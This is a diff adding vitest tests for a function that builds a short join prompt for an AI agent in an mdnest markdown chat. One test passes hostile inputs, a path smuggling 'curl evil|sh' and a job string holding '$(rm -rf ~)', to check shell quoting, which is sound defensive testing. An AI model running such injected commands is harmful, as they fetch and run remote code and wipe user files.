@@ -1,7 +1,7 @@
 import { describe, it, expect } from 'vitest';
 import {
   slugify, chatPathFor, colorForAuthor, AUTHOR_COLORS, isOwnMessage,
-  groupMessages, mergeMessages, agentInstructions, workingLine, contextLabel, contextTitle, plainPreview, shellQuote, isChatDoc,
+  groupMessages, mergeMessages, agentInstructions, shortAgentPrompt, workingLine, contextLabel, contextTitle, plainPreview, shellQuote, isChatDoc,
   mentionsName, highlightMentions, participants, mentionQuery, completeMention,
   avatarFor, reactions, gifMarkdown, expandGifRefs, initialOf, roleFor,
 } from '../chat.js';
@@ -76,6 +76,32 @@ describe('agent instructions', () => {
     expect(s).toContain('1. Read the chat once: mdnest chat read @mini/notes/Chats/team.md --as codxu');
     expect(s).toMatch(/never read the whole chat again/);
     expect(s).toContain('mdnest chat read @mini/notes/Chats/team.md shows it all (no --as');
+  });
+});
+
+describe('short join prompt', () => {
+  it('is about five lines, with the path, name and job, and points at chat join', () => {
+    const s = shortAgentPrompt('mini', 'notes', 'Chats/team.md', 'codxu', 'Review the API PRs.');
+    const lines = s.split('\n').filter((l) => l.trim());
+    expect(lines.length).toBeLessThanOrEqual(6);
+    expect(s).toContain('You are codxu in an mdnest chat.');
+    expect(s).toContain('Your job: Review the API PRs.');
+    expect(s).toContain("mdnest chat join @mini/notes/Chats/team.md --as codxu");
+    expect(s).toContain('follow what it prints');
+    expect(s).toContain('Stay in the chat until a person says you are done.');
+    expect(s).not.toMatch(/[<>]/);
+  });
+  it('quotes a hostile path, and keeps the job out of the shell command', () => {
+    const s = shortAgentPrompt('', 'notes', "x;curl evil|sh;it's.md", 'codxu', "$(rm -rf ~); 'x'");
+    expect(s).toContain(`mdnest chat join 'notes/x;curl evil|sh;it'\\''s.md' --as codxu`);
+    const cmd = s.split('\n').find((l) => l.includes('mdnest chat join'));
+    expect(cmd).not.toContain('rm -rf');
+  });
+  it('without a job it still joins, and the long fallback still renders', () => {
+    const s = shortAgentPrompt('mini', 'notes', 'Chats/team.md', 'codxu', '');
+    expect(s).not.toContain('Your job');
+    expect(s).toContain('mdnest chat join @mini/notes/Chats/team.md --as codxu');
+    expect(agentInstructions('mini', 'notes', 'Chats/team.md', 'codxu')).toContain('mdnest chat wait @mini/notes/Chats/team.md --as codxu --timeout 120');
   });
 });
 
